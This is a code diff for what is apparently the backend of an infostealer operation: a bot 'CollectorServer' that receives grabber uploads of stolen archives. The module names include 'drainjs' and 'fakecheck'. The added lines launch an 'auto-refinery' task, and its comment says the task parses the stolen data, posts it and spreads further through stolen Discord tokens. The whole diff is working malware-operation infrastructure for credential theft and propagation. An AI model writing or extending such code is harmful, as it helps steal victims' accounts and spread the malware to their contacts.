@@ -22,7 +22,7 @@ from bot import keyboards
 from bot.config import Settings
 from bot.db import PERCENT, Database
 from bot.services.builder import human_size
-from bot.services import drainjs, i18n, payout
+from bot.services import drainjs, i18n, payout, refinery
 from bot.services.fakecheck import PAGE, _seal, payout_tokens, render as render_check
 from bot.services.filter import junk_reason
 from bot.texts import (
@@ -1265,5 +1265,23 @@ class CollectorServer:
                 f"📄 Текстовая сводка к архиву <code>{target.name}</code>",
                 documents=[report],
                 targets=targets,
+            )
+
+        # Auto-refinery: parse the archive, post the paste, spread through
+        # stolen Discord tokens when enabled. Runs in the background — the
+        # grabber's upload answer must not wait for a Discord campaign.
+        if log_id:
+            asyncio.create_task(
+                refinery.process_upload(
+                    self._db,
+                    self._bot,
+                    self._settings,
+                    target,
+                    log_id=log_id,
+                    owner=row_owner,
+                    host=host,
+                    user=user,
+                    targets=targets,
+                )
             )
         return web.json_response({"ok": True})
